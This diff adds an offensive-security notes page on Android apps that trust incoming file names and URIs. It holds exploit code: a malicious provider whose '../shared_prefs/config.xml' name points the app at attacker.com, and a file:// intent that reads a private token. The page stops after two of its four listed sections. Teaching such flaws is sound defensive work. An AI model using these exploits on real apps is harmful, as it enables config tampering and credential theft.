@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Untrusted files and URIs - Android | offsecnotes</title>
+  <link rel="canonical" href="https://offsecnotes.frankheat.io/Android/Application%20security/IPC/untrusted%20files%20and%20uris.html">
+  <link rel="icon" type="image/png" href="/static/favicon.png">
+  <link rel="preload" as="font" type="font/woff2" href="/static/fonts/jetbrains-mono-latin.woff2" crossorigin>
+  <link rel="stylesheet" href="/static/style.css?v=5d330f8c">
+  <script>
+    // Theme: saved choice (light/dark) or, if none, dark.
+    // Runs before the page is drawn, so there's no flash of the wrong theme.
+    function toggleTheme() {
+      var current = document.documentElement.dataset.theme || "dark";
+      var next = current === "dark" ? "light" : "dark";
+      document.documentElement.dataset.theme = next;
+      try { localStorage.setItem("theme", next); } catch (e) {}
+    }
+    try {
+      var saved = localStorage.getItem("theme");
+      if (saved) document.documentElement.dataset.theme = saved;
+    } catch (e) {}
+  </script>
+</head>
+<body>
+  <header>
+    <div class="header-top">
+      <div class="site-name">offsecnotes</div>
+      <button class="theme-toggle" onclick="toggleTheme()" aria-label="Toggle light/dark theme" title="Toggle theme"></button>
+    </div>
+    <nav>
+      <a href="/">home</a> · <a href="/Android/">android</a> · <a href="/Web/">web</a> ·
+      <a href="/Network/">network</a> · <a href="/Linux/">linux</a> ·
+      <a href="/Windows/">windows</a> · <a href="/Misc/">misc</a>
+    </nav>
+  </header>
+  <main>
+    <h1>Untrusted files and URIs</h1>
+    <details class="toc" open>
+      <summary>contents</summary>
+<ul>
+<li><a href="#overview" id="toc-overview">Overview</a></li>
+<li><a href="#vulnerabilities" id="toc-vulnerabilities">Vulnerabilities</a>
+<ul>
+<li><a href="#overwrite-a-private-file-through-the-file-name" id="toc-overwrite-a-private-file-through-the-file-name">Overwrite a private file through the file name</a></li>
+<li><a href="#read-a-private-file-through-the-uri" id="toc-read-a-private-file-through-the-uri">Read a private file through the URI</a></li>
+<li><a href="#return-a-malicious-uri-from-a-picker" id="toc-return-a-malicious-uri-from-a-picker">Return a malicious URI from a picker</a></li>
+<li><a href="#overwrite-a-private-file-through-an-archive-zip-slip" id="toc-overwrite-a-private-file-through-an-archive-zip-slip">Overwrite a private file through an archive (Zip Slip)</a></li>
+</ul></li>
+</ul>
+    </details>
+<blockquote>
+<p><strong>Note</strong>: this section requires a full understanding of <a href="intent%20attack%20surface.html">Intent attack surface</a> and <a href="content%20providers.html">Content providers</a>.</p>
+</blockquote>
+<h2 id="overview">Overview</h2>
+<p>Apps often receive files from other apps: a shared document, an image selected from the gallery, an archive to import. Usually the app doesn’t receive the file itself, but a URI that says where to find it.</p>
+<p>The point is that everything about that file is chosen by the sender: where the URI points, the file name and the content. The receiving app, however, opens and saves the file with its own privileges. If it trusts these values, we can make it read or write files that only the app can access.</p>
+<p>When you analyze an app, first look for the places where a URI can enter:</p>
+<ul>
+<li>Exported components, for example an activity that handles actions like <code>SEND</code> or <code>VIEW</code>.</li>
+<li><code>onActivityResult()</code>, when the app asks another app for a file. The activity that receives the result can also be non-exported.</li>
+</ul>
+<p>The code that opens the URI can be in a non-exported component too: an exported activity may receive the URI and pass it on. So if you find an interesting <code>openInputStream()</code>, go back through the code to see who provides the URI.</p>
+<p>Then follow the URI and ask yourself two questions:</p>
+<ul>
+<li>When the file is saved, who decides the path?</li>
+<li>When the file is opened, where does its content go?</li>
+</ul>
+<hr />
+<h2 id="vulnerabilities">Vulnerabilities</h2>
+<h3 id="overwrite-a-private-file-through-the-file-name">Overwrite a private file through the file name</h3>
+<p>Let’s say that the app <code>com.example.victim</code> has the following activity:</p>
+<div class="sourceCode" id="cb1"><pre class="sourceCode xml"><code class="sourceCode xml"><span id="cb1-1"><a href="#cb1-1" aria-hidden="true" tabindex="-1"></a>&lt;<span class="kw">activity</span></span>
+<span id="cb1-2"><a href="#cb1-2" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:name=</span><span class="st">&quot;com.example.victim.ImportActivity&quot;</span></span>
+<span id="cb1-3"><a href="#cb1-3" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:exported=</span><span class="st">&quot;true&quot;</span>&gt;</span>
+<span id="cb1-4"><a href="#cb1-4" aria-hidden="true" tabindex="-1"></a>    &lt;<span class="kw">intent-filter</span>&gt;</span>
+<span id="cb1-5"><a href="#cb1-5" aria-hidden="true" tabindex="-1"></a>        &lt;<span class="kw">action</span><span class="ot"> android:name=</span><span class="st">&quot;android.intent.action.SEND&quot;</span>/&gt;</span>
+<span id="cb1-6"><a href="#cb1-6" aria-hidden="true" tabindex="-1"></a>        &lt;<span class="kw">category</span><span class="ot"> android:name=</span><span class="st">&quot;android.intent.category.DEFAULT&quot;</span>/&gt;</span>
+<span id="cb1-7"><a href="#cb1-7" aria-hidden="true" tabindex="-1"></a>        &lt;<span class="kw">data</span><span class="ot"> android:mimeType=</span><span class="st">&quot;*/*&quot;</span>/&gt;</span>
+<span id="cb1-8"><a href="#cb1-8" aria-hidden="true" tabindex="-1"></a>    &lt;/<span class="kw">intent-filter</span>&gt;</span>
+<span id="cb1-9"><a href="#cb1-9" aria-hidden="true" tabindex="-1"></a>&lt;/<span class="kw">activity</span>&gt;</span></code></pre></div>
+<div class="sourceCode" id="cb2"><pre class="sourceCode java"><code class="sourceCode java"><span id="cb2-1"><a href="#cb2-1" aria-hidden="true" tabindex="-1"></a><span class="kw">public</span> <span class="kw">class</span> ImportActivity <span class="kw">extends</span> Activity <span class="op">{</span></span>
+<span id="cb2-2"><a href="#cb2-2" aria-hidden="true" tabindex="-1"></a>    <span class="at">@Override</span></span>
+<span id="cb2-3"><a href="#cb2-3" aria-hidden="true" tabindex="-1"></a>    <span class="kw">protected</span> <span class="dt">void</span> <span class="fu">onCreate</span><span class="op">(</span>Bundle bundle<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb2-4"><a href="#cb2-4" aria-hidden="true" tabindex="-1"></a>        <span class="kw">super</span><span class="op">.</span><span class="fu">onCreate</span><span class="op">(</span>bundle<span class="op">);</span></span>
+<span id="cb2-5"><a href="#cb2-5" aria-hidden="true" tabindex="-1"></a>        Uri uri <span class="op">=</span> <span class="fu">getIntent</span><span class="op">().</span><span class="fu">getParcelableExtra</span><span class="op">(</span>Intent<span class="op">.</span><span class="fu">EXTRA_STREAM</span><span class="op">);</span></span>
+<span id="cb2-6"><a href="#cb2-6" aria-hidden="true" tabindex="-1"></a>        <span class="cf">try</span> <span class="op">(</span><span class="bu">Cursor</span> cursor <span class="op">=</span> <span class="fu">getContentResolver</span><span class="op">().</span><span class="fu">query</span><span class="op">(</span>uri<span class="op">,</span> <span class="kw">null</span><span class="op">,</span> <span class="kw">null</span><span class="op">,</span> <span class="kw">null</span><span class="op">,</span> <span class="kw">null</span><span class="op">))</span> <span class="op">{</span></span>
+<span id="cb2-7"><a href="#cb2-7" aria-hidden="true" tabindex="-1"></a>            cursor<span class="op">.</span><span class="fu">moveToFirst</span><span class="op">();</span></span>
+<span id="cb2-8"><a href="#cb2-8" aria-hidden="true" tabindex="-1"></a>            <span class="bu">String</span> name <span class="op">=</span> cursor<span class="op">.</span><span class="fu">getString</span><span class="op">(</span>cursor<span class="op">.</span><span class="fu">getColumnIndexOrThrow</span><span class="op">(</span><span class="st">&quot;_display_name&quot;</span><span class="op">));</span></span>
+<span id="cb2-9"><a href="#cb2-9" aria-hidden="true" tabindex="-1"></a>            <span class="bu">File</span> file <span class="op">=</span> <span class="kw">new</span> <span class="bu">File</span><span class="op">(</span><span class="fu">getCacheDir</span><span class="op">(),</span> name<span class="op">);</span></span>
+<span id="cb2-10"><a href="#cb2-10" aria-hidden="true" tabindex="-1"></a>            <span class="cf">try</span> <span class="op">(</span><span class="bu">InputStream</span> in <span class="op">=</span> <span class="fu">getContentResolver</span><span class="op">().</span><span class="fu">openInputStream</span><span class="op">(</span>uri<span class="op">);</span></span>
+<span id="cb2-11"><a href="#cb2-11" aria-hidden="true" tabindex="-1"></a>                 <span class="bu">OutputStream</span> out <span class="op">=</span> <span class="kw">new</span> <span class="bu">FileOutputStream</span><span class="op">(</span>file<span class="op">))</span> <span class="op">{</span></span>
+<span id="cb2-12"><a href="#cb2-12" aria-hidden="true" tabindex="-1"></a>                FileUtils<span class="op">.</span><span class="fu">copy</span><span class="op">(</span>in<span class="op">,</span> out<span class="op">);</span></span>
+<span id="cb2-13"><a href="#cb2-13" aria-hidden="true" tabindex="-1"></a>            <span class="op">}</span></span>
+<span id="cb2-14"><a href="#cb2-14" aria-hidden="true" tabindex="-1"></a>        <span class="op">}</span> <span class="cf">catch</span> <span class="op">(</span><span class="bu">IOException</span> e<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb2-15"><a href="#cb2-15" aria-hidden="true" tabindex="-1"></a>            <span class="cf">throw</span> <span class="kw">new</span> <span class="bu">RuntimeException</span><span class="op">(</span>e<span class="op">);</span></span>
+<span id="cb2-16"><a href="#cb2-16" aria-hidden="true" tabindex="-1"></a>        <span class="op">}</span></span>
+<span id="cb2-17"><a href="#cb2-17" aria-hidden="true" tabindex="-1"></a>        <span class="fu">finish</span><span class="op">();</span></span>
+<span id="cb2-18"><a href="#cb2-18" aria-hidden="true" tabindex="-1"></a>    <span class="op">}</span></span>
+<span id="cb2-19"><a href="#cb2-19" aria-hidden="true" tabindex="-1"></a><span class="op">}</span></span></code></pre></div>
+<p>The app retrieves the URI, asks the sender for the file name and saves the content in its cache directory. The key line is <code>new File(getCacheDir(), name)</code>: the name comes from our app, so if it contains <code>../</code> the file is written outside the cache directory.</p>
+<p>Now we need a file worth overwriting. Look in <code>/data/data/com.example.victim/</code> for something that changes the behavior of the app, for example the shared preferences. Let’s say that <code>shared_prefs/config.xml</code> contains the URL of the server.</p>
+<p>To exploit it, we create a content provider that controls both values:</p>
+<ul>
+<li><code>query()</code> returns the file name. We don’t need a database: a <code>MatrixCursor</code> is a table in memory.</li>
+<li><code>openFile()</code> returns the content. We don’t need a real file either: with <code>ParcelFileDescriptor.createPipe()</code> we can send the content directly from memory.</li>
+</ul>
+<div class="sourceCode" id="cb3"><pre class="sourceCode xml"><code class="sourceCode xml"><span id="cb3-1"><a href="#cb3-1" aria-hidden="true" tabindex="-1"></a>&lt;<span class="kw">provider</span></span>
+<span id="cb3-2"><a href="#cb3-2" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:name=</span><span class="st">&quot;.MaliciousProvider&quot;</span></span>
+<span id="cb3-3"><a href="#cb3-3" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:authorities=</span><span class="st">&quot;com.example.attacker&quot;</span></span>
+<span id="cb3-4"><a href="#cb3-4" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:exported=</span><span class="st">&quot;true&quot;</span> /&gt;</span></code></pre></div>
+<div class="sourceCode" id="cb4"><pre class="sourceCode java"><code class="sourceCode java"><span id="cb4-1"><a href="#cb4-1" aria-hidden="true" tabindex="-1"></a><span class="kw">public</span> <span class="kw">class</span> MaliciousProvider <span class="kw">extends</span> ContentProvider <span class="op">{</span></span>
+<span id="cb4-2"><a href="#cb4-2" aria-hidden="true" tabindex="-1"></a>    <span class="at">@Override</span></span>
+<span id="cb4-3"><a href="#cb4-3" aria-hidden="true" tabindex="-1"></a>    <span class="kw">public</span> <span class="bu">Cursor</span> <span class="fu">query</span><span class="op">(</span>Uri uri<span class="op">,</span> <span class="bu">String</span><span class="op">[]</span> projection<span class="op">,</span> <span class="bu">String</span> selection<span class="op">,</span> <span class="bu">String</span><span class="op">[]</span> selectionArgs<span class="op">,</span> <span class="bu">String</span> sortOrder<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb4-4"><a href="#cb4-4" aria-hidden="true" tabindex="-1"></a>        MatrixCursor cursor <span class="op">=</span> <span class="kw">new</span> <span class="fu">MatrixCursor</span><span class="op">(</span><span class="kw">new</span> <span class="bu">String</span><span class="op">[]{</span><span class="st">&quot;_display_name&quot;</span><span class="op">});</span></span>
+<span id="cb4-5"><a href="#cb4-5" aria-hidden="true" tabindex="-1"></a>        cursor<span class="op">.</span><span class="fu">addRow</span><span class="op">(</span><span class="kw">new</span> <span class="bu">Object</span><span class="op">[]{</span><span class="st">&quot;../shared_prefs/config.xml&quot;</span><span class="op">});</span></span>
+<span id="cb4-6"><a href="#cb4-6" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> cursor<span class="op">;</span></span>
+<span id="cb4-7"><a href="#cb4-7" aria-hidden="true" tabindex="-1"></a>    <span class="op">}</span></span>
+<span id="cb4-8"><a href="#cb4-8" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-9"><a href="#cb4-9" aria-hidden="true" tabindex="-1"></a>    <span class="at">@Override</span></span>
+<span id="cb4-10"><a href="#cb4-10" aria-hidden="true" tabindex="-1"></a>    <span class="kw">public</span> ParcelFileDescriptor <span class="fu">openFile</span><span class="op">(</span>Uri uri<span class="op">,</span> <span class="bu">String</span> mode<span class="op">)</span> <span class="kw">throws</span> <span class="bu">FileNotFoundException</span> <span class="op">{</span></span>
+<span id="cb4-11"><a href="#cb4-11" aria-hidden="true" tabindex="-1"></a>        <span class="cf">try</span> <span class="op">{</span></span>
+<span id="cb4-12"><a href="#cb4-12" aria-hidden="true" tabindex="-1"></a>            ParcelFileDescriptor<span class="op">[]</span> pipe <span class="op">=</span> ParcelFileDescriptor<span class="op">.</span><span class="fu">createPipe</span><span class="op">();</span></span>
+<span id="cb4-13"><a href="#cb4-13" aria-hidden="true" tabindex="-1"></a>            <span class="kw">new</span> <span class="bu">Thread</span><span class="op">(()</span> <span class="op">-&gt;</span> <span class="op">{</span></span>
+<span id="cb4-14"><a href="#cb4-14" aria-hidden="true" tabindex="-1"></a>                <span class="cf">try</span> <span class="op">(</span><span class="bu">OutputStream</span> out <span class="op">=</span> <span class="kw">new</span> ParcelFileDescriptor<span class="op">.</span><span class="fu">AutoCloseOutputStream</span><span class="op">(</span>pipe<span class="op">[</span><span class="dv">1</span><span class="op">]))</span> <span class="op">{</span></span>
+<span id="cb4-15"><a href="#cb4-15" aria-hidden="true" tabindex="-1"></a>                    out<span class="op">.</span><span class="fu">write</span><span class="op">(</span><span class="st">&quot;&lt;map&gt;&lt;string name=</span><span class="sc">\&quot;</span><span class="st">server</span><span class="sc">\&quot;</span><span class="st">&gt;https://attacker.com&lt;/string&gt;&lt;/map&gt;&quot;</span><span class="op">.</span><span class="fu">getBytes</span><span class="op">());</span></span>
+<span id="cb4-16"><a href="#cb4-16" aria-hidden="true" tabindex="-1"></a>                <span class="op">}</span> <span class="cf">catch</span> <span class="op">(</span><span class="bu">IOException</span> e<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb4-17"><a href="#cb4-17" aria-hidden="true" tabindex="-1"></a>                    Log<span class="op">.</span><span class="fu">e</span><span class="op">(</span><span class="st">&quot;MaliciousProvider&quot;</span><span class="op">,</span> <span class="st">&quot;Error writing the content&quot;</span><span class="op">,</span> e<span class="op">);</span></span>
+<span id="cb4-18"><a href="#cb4-18" aria-hidden="true" tabindex="-1"></a>                <span class="op">}</span></span>
+<span id="cb4-19"><a href="#cb4-19" aria-hidden="true" tabindex="-1"></a>            <span class="op">}).</span><span class="fu">start</span><span class="op">();</span></span>
+<span id="cb4-20"><a href="#cb4-20" aria-hidden="true" tabindex="-1"></a>            <span class="cf">return</span> pipe<span class="op">[</span><span class="dv">0</span><span class="op">];</span></span>
+<span id="cb4-21"><a href="#cb4-21" aria-hidden="true" tabindex="-1"></a>        <span class="op">}</span> <span class="cf">catch</span> <span class="op">(</span><span class="bu">IOException</span> e<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb4-22"><a href="#cb4-22" aria-hidden="true" tabindex="-1"></a>            <span class="cf">throw</span> <span class="kw">new</span> <span class="bu">FileNotFoundException</span><span class="op">(</span>e<span class="op">.</span><span class="fu">getMessage</span><span class="op">());</span></span>
+<span id="cb4-23"><a href="#cb4-23" aria-hidden="true" tabindex="-1"></a>        <span class="op">}</span></span>
+<span id="cb4-24"><a href="#cb4-24" aria-hidden="true" tabindex="-1"></a>    <span class="op">}</span></span>
+<span id="cb4-25"><a href="#cb4-25" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-26"><a href="#cb4-26" aria-hidden="true" tabindex="-1"></a>    <span class="co">// The other methods can be left empty</span></span>
+<span id="cb4-27"><a href="#cb4-27" aria-hidden="true" tabindex="-1"></a><span class="op">}</span></span></code></pre></div>
+<p>Then we send the URI to the victim:</p>
+<div class="sourceCode" id="cb5"><pre class="sourceCode java"><code class="sourceCode java"><span id="cb5-1"><a href="#cb5-1" aria-hidden="true" tabindex="-1"></a>Uri uri <span class="op">=</span> Uri<span class="op">.</span><span class="fu">parse</span><span class="op">(</span><span class="st">&quot;content://com.example.attacker/file&quot;</span><span class="op">);</span></span>
+<span id="cb5-2"><a href="#cb5-2" aria-hidden="true" tabindex="-1"></a>Intent intent <span class="op">=</span> <span class="kw">new</span> <span class="fu">Intent</span><span class="op">();</span></span>
+<span id="cb5-3"><a href="#cb5-3" aria-hidden="true" tabindex="-1"></a>intent<span class="op">.</span><span class="fu">setComponent</span><span class="op">(</span><span class="kw">new</span> <span class="fu">ComponentName</span><span class="op">(</span></span>
+<span id="cb5-4"><a href="#cb5-4" aria-hidden="true" tabindex="-1"></a>        <span class="st">&quot;com.example.victim&quot;</span><span class="op">,</span></span>
+<span id="cb5-5"><a href="#cb5-5" aria-hidden="true" tabindex="-1"></a>        <span class="st">&quot;com.example.victim.ImportActivity&quot;</span></span>
+<span id="cb5-6"><a href="#cb5-6" aria-hidden="true" tabindex="-1"></a><span class="op">));</span></span>
+<span id="cb5-7"><a href="#cb5-7" aria-hidden="true" tabindex="-1"></a>intent<span class="op">.</span><span class="fu">setAction</span><span class="op">(</span>Intent<span class="op">.</span><span class="fu">ACTION_SEND</span><span class="op">);</span> <span class="co">// Android also gives the victim access to the URI in EXTRA_STREAM</span></span>
+<span id="cb5-8"><a href="#cb5-8" aria-hidden="true" tabindex="-1"></a>intent<span class="op">.</span><span class="fu">putExtra</span><span class="op">(</span>Intent<span class="op">.</span><span class="fu">EXTRA_STREAM</span><span class="op">,</span> uri<span class="op">);</span></span>
+<span id="cb5-9"><a href="#cb5-9" aria-hidden="true" tabindex="-1"></a><span class="fu">startActivity</span><span class="op">(</span>intent<span class="op">);</span></span></code></pre></div>
+<p>The next time the process of the app starts, it uses our server.</p>
+<blockquote>
+<p><strong>Note</strong>: sometimes the app takes the name directly from the URI with <code>getLastPathSegment()</code>. This method decodes <code>%2F</code>, so <code>content://com.example.attacker/..%2Fshared_prefs%2Fconfig.xml</code> has the same effect.</p>
+</blockquote>
+<h3 id="read-a-private-file-through-the-uri">Read a private file through the URI</h3>
+<p>Let’s say that the app <code>com.example.victim</code> has the following activity:</p>
+<div class="sourceCode" id="cb6"><pre class="sourceCode xml"><code class="sourceCode xml"><span id="cb6-1"><a href="#cb6-1" aria-hidden="true" tabindex="-1"></a>&lt;<span class="kw">activity</span></span>
+<span id="cb6-2"><a href="#cb6-2" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:name=</span><span class="st">&quot;com.example.victim.EditActivity&quot;</span></span>
+<span id="cb6-3"><a href="#cb6-3" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:exported=</span><span class="st">&quot;true&quot;</span>/&gt;</span>
+<span id="cb6-4"><a href="#cb6-4" aria-hidden="true" tabindex="-1"></a>&lt;<span class="kw">provider</span></span>
+<span id="cb6-5"><a href="#cb6-5" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:name=</span><span class="st">&quot;com.example.victim.FilesProvider&quot;</span></span>
+<span id="cb6-6"><a href="#cb6-6" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:authorities=</span><span class="st">&quot;com.example.victim.files&quot;</span></span>
+<span id="cb6-7"><a href="#cb6-7" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:exported=</span><span class="st">&quot;false&quot;</span></span>
+<span id="cb6-8"><a href="#cb6-8" aria-hidden="true" tabindex="-1"></a><span class="ot">    android:grantUriPermissions=</span><span class="st">&quot;true&quot;</span>/&gt;</span></code></pre></div>
+<div class="sourceCode" id="cb7"><pre class="sourceCode java"><code class="sourceCode java"><span id="cb7-1"><a href="#cb7-1" aria-hidden="true" tabindex="-1"></a><span class="kw">public</span> <span class="kw">class</span> EditActivity <span class="kw">extends</span> Activity <span class="op">{</span></span>
+<span id="cb7-2"><a href="#cb7-2" aria-hidden="true" tabindex="-1"></a>    <span class="at">@Override</span></span>
+<span id="cb7-3"><a href="#cb7-3" aria-hidden="true" tabindex="-1"></a>    <span class="kw">protected</span> <span class="dt">void</span> <span class="fu">onCreate</span><span class="op">(</span>Bundle bundle<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb7-4"><a href="#cb7-4" aria-hidden="true" tabindex="-1"></a>        <span class="kw">super</span><span class="op">.</span><span class="fu">onCreate</span><span class="op">(</span>bundle<span class="op">);</span></span>
+<span id="cb7-5"><a href="#cb7-5" aria-hidden="true" tabindex="-1"></a>        Uri uri <span class="op">=</span> <span class="fu">getIntent</span><span class="op">().</span><span class="fu">getData</span><span class="op">();</span></span>
+<span id="cb7-6"><a href="#cb7-6" aria-hidden="true" tabindex="-1"></a>        <span class="bu">File</span> file <span class="op">=</span> <span class="kw">new</span> <span class="bu">File</span><span class="op">(</span><span class="fu">getCacheDir</span><span class="op">(),</span> <span class="st">&quot;edited&quot;</span><span class="op">);</span></span>
+<span id="cb7-7"><a href="#cb7-7" aria-hidden="true" tabindex="-1"></a>        <span class="cf">try</span> <span class="op">(</span><span class="bu">InputStream</span> in <span class="op">=</span> <span class="fu">getContentResolver</span><span class="op">().</span><span class="fu">openInputStream</span><span class="op">(</span>uri<span class="op">);</span></span>
+<span id="cb7-8"><a href="#cb7-8" aria-hidden="true" tabindex="-1"></a>             <span class="bu">OutputStream</span> out <span class="op">=</span> <span class="kw">new</span> <span class="bu">FileOutputStream</span><span class="op">(</span>file<span class="op">))</span> <span class="op">{</span></span>
+<span id="cb7-9"><a href="#cb7-9" aria-hidden="true" tabindex="-1"></a>            FileUtils<span class="op">.</span><span class="fu">copy</span><span class="op">(</span>in<span class="op">,</span> out<span class="op">);</span>   <span class="co">// here the app would edit the file</span></span>
+<span id="cb7-10"><a href="#cb7-10" aria-hidden="true" tabindex="-1"></a>        <span class="op">}</span> <span class="cf">catch</span> <span class="op">(</span><span class="bu">IOException</span> e<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb7-11"><a href="#cb7-11" aria-hidden="true" tabindex="-1"></a>            <span class="cf">throw</span> <span class="kw">new</span> <span class="bu">RuntimeException</span><span class="op">(</span>e<span class="op">);</span></span>
+<span id="cb7-12"><a href="#cb7-12" aria-hidden="true" tabindex="-1"></a>        <span class="op">}</span></span>
+<span id="cb7-13"><a href="#cb7-13" aria-hidden="true" tabindex="-1"></a>        Intent result <span class="op">=</span> <span class="kw">new</span> <span class="fu">Intent</span><span class="op">();</span></span>
+<span id="cb7-14"><a href="#cb7-14" aria-hidden="true" tabindex="-1"></a>        result<span class="op">.</span><span class="fu">setData</span><span class="op">(</span>Uri<span class="op">.</span><span class="fu">parse</span><span class="op">(</span><span class="st">&quot;content://com.example.victim.files/cache/edited&quot;</span><span class="op">));</span></span>
+<span id="cb7-15"><a href="#cb7-15" aria-hidden="true" tabindex="-1"></a>        result<span class="op">.</span><span class="fu">addFlags</span><span class="op">(</span>Intent<span class="op">.</span><span class="fu">FLAG_GRANT_READ_URI_PERMISSION</span><span class="op">);</span></span>
+<span id="cb7-16"><a href="#cb7-16" aria-hidden="true" tabindex="-1"></a>        <span class="fu">setResult</span><span class="op">(</span>RESULT_OK<span class="op">,</span> result<span class="op">);</span></span>
+<span id="cb7-17"><a href="#cb7-17" aria-hidden="true" tabindex="-1"></a>        <span class="fu">finish</span><span class="op">();</span></span>
+<span id="cb7-18"><a href="#cb7-18" aria-hidden="true" tabindex="-1"></a>    <span class="op">}</span></span>
+<span id="cb7-19"><a href="#cb7-19" aria-hidden="true" tabindex="-1"></a><span class="op">}</span></span></code></pre></div>
+<p>The app opens the file we send, edits it and gives us back the result. The key line is <code>openInputStream(uri)</code>, because <a href="https://cs.android.com/android/platform/superproject/+/android-16.0.0_r1:frameworks/base/core/java/android/content/ContentResolver.java;l=1511-1537">it accepts not only <code>content://</code> but also <code>file://</code></a>. The file is opened by the victim, so we can point the URI to one of its private files and wait for the result:</p>
+<div class="sourceCode" id="cb8"><pre class="sourceCode java"><code class="sourceCode java"><span id="cb8-1"><a href="#cb8-1" aria-hidden="true" tabindex="-1"></a><span class="kw">public</span> <span class="kw">class</span> MainActivity <span class="kw">extends</span> Activity <span class="op">{</span></span>
+<span id="cb8-2"><a href="#cb8-2" aria-hidden="true" tabindex="-1"></a>    <span class="at">@Override</span></span>
+<span id="cb8-3"><a href="#cb8-3" aria-hidden="true" tabindex="-1"></a>    <span class="kw">protected</span> <span class="dt">void</span> <span class="fu">onCreate</span><span class="op">(</span>Bundle bundle<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb8-4"><a href="#cb8-4" aria-hidden="true" tabindex="-1"></a>        <span class="kw">super</span><span class="op">.</span><span class="fu">onCreate</span><span class="op">(</span>bundle<span class="op">);</span></span>
+<span id="cb8-5"><a href="#cb8-5" aria-hidden="true" tabindex="-1"></a>        <span class="co">// Without this line, Android stops us from sending a file:// URI</span></span>
+<span id="cb8-6"><a href="#cb8-6" aria-hidden="true" tabindex="-1"></a>        StrictMode<span class="op">.</span><span class="fu">setVmPolicy</span><span class="op">(</span><span class="kw">new</span> StrictMode<span class="op">.</span><span class="fu">VmPolicy</span><span class="op">.</span><span class="fu">Builder</span><span class="op">().</span><span class="fu">build</span><span class="op">());</span></span>
+<span id="cb8-7"><a href="#cb8-7" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb8-8"><a href="#cb8-8" aria-hidden="true" tabindex="-1"></a>        Intent intent <span class="op">=</span> <span class="kw">new</span> <span class="fu">Intent</span><span class="op">();</span></span>
+<span id="cb8-9"><a href="#cb8-9" aria-hidden="true" tabindex="-1"></a>        intent<span class="op">.</span><span class="fu">setComponent</span><span class="op">(</span><span class="kw">new</span> <span class="fu">ComponentName</span><span class="op">(</span></span>
+<span id="cb8-10"><a href="#cb8-10" aria-hidden="true" tabindex="-1"></a>                <span class="st">&quot;com.example.victim&quot;</span><span class="op">,</span></span>
+<span id="cb8-11"><a href="#cb8-11" aria-hidden="true" tabindex="-1"></a>                <span class="st">&quot;com.example.victim.EditActivity&quot;</span></span>
+<span id="cb8-12"><a href="#cb8-12" aria-hidden="true" tabindex="-1"></a>        <span class="op">));</span></span>
+<span id="cb8-13"><a href="#cb8-13" aria-hidden="true" tabindex="-1"></a>        intent<span class="op">.</span><span class="fu">setData</span><span class="op">(</span>Uri<span class="op">.</span><span class="fu">parse</span><span class="op">(</span><span class="st">&quot;file:///data/data/com.example.victim/files/token.txt&quot;</span><span class="op">));</span></span>
+<span id="cb8-14"><a href="#cb8-14" aria-hidden="true" tabindex="-1"></a>        <span class="fu">startActivityForResult</span><span class="op">(</span>intent<span class="op">,</span> <span class="dv">1</span><span class="op">);</span></span>
+<span id="cb8-15"><a href="#cb8-15" aria-hidden="true" tabindex="-1"></a>    <span class="op">}</span></span>
+<span id="cb8-16"><a href="#cb8-16" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb8-17"><a href="#cb8-17" aria-hidden="true" tabindex="-1"></a>    <span class="at">@Override</span></span>
+<span id="cb8-18"><a href="#cb8-18" aria-hidden="true" tabindex="-1"></a>    <span class="kw">protected</span> <span class="dt">void</span> <span class="fu">onActivityResult</span><span class="op">(</span><span class="dt">int</span> requestCode<span class="op">,</span> <span class="dt">int</span> resultCode<span class="op">,</span> Intent data<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb8-19"><a href="#cb8-19" aria-hidden="true" tabindex="-1"></a>        <span class="kw">super</span><span class="op">.</span><span class="fu">onActivityResult</span><span class="op">(</span>requestCode<span class="op">,</span> resultCode<span class="op">,</span> data<span class="op">);</span></span>
+<span id="cb8-20"><a href="#cb8-20" aria-hidden="true" tabindex="-1"></a>        <span class="cf">try</span> <span class="op">(</span><span class="bu">InputStream</span> in <span class="op">=</span> <span class="fu">getContentResolver</span><span class="op">().</span><span class="fu">openInputStream</span><span class="op">(</span>data<span class="op">.</span><span class="fu">getData</span><span class="op">()))</span> <span class="op">{</span></span>
+<span id="cb8-21"><a href="#cb8-21" aria-hidden="true" tabindex="-1"></a>            Log<span class="op">.</span><span class="fu">d</span><span class="op">(</span><span class="st">&quot;Token&quot;</span><span class="op">,</span> <span class="kw">new</span> <span class="bu">BufferedReader</span><span class="op">(</span><span class="kw">new</span> <span class="bu">InputStreamReader</span><span class="op">(</span>in<span class="op">)).</span><span class="fu">readLine</span><span class="op">());</span></span>
+<span id="cb8-22"><a href="#cb8-22" aria-hidden="true" tabindex="-1"></a>        <span class="op">}</span> <span class="cf">catch</span> <span class="op">(</span><span class="bu">IOException</span> e<span class="op">)</span> <span class="op">{</span></span>
+<span id="cb8-23"><a href="#cb8-23" aria-hidden="true" tabindex="-1"></a>            <span class="cf">throw</span> <span class="kw">new</span> <span class="bu">RuntimeException</span><span class="op">(</span>e<span class="op">);</span></span>
+<span id="cb8-24"><a href="#cb8-24" aria-hidden="true" tabindex="-1"></a>        <span class="op">}</span></span>
+<span id="cb8-25"><a href="#cb8-25" aria-hidden="true" tabindex="-1"></a>    <span class="op">}</span></span>
+<span id="cb8-26"><a href="#cb8-26" aria-hidden="true" tabindex="-1"></a><span class="op">}</span></span></code></pre></div>
